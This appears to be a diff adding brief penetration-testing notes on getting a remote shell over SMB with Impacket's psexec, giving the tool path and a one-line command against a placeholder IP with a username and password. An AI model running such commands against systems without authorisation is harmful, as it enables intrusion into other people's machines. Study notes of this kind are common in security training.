@@ -1,0 +1,6 @@
+SMB exploit with the help of PsExec
+
+
+ /usr/bin/impacket-psexec :- Psexec from Impacket
+
+./impacket-psexec username@<IP address> :- After the password, we will get the shell 
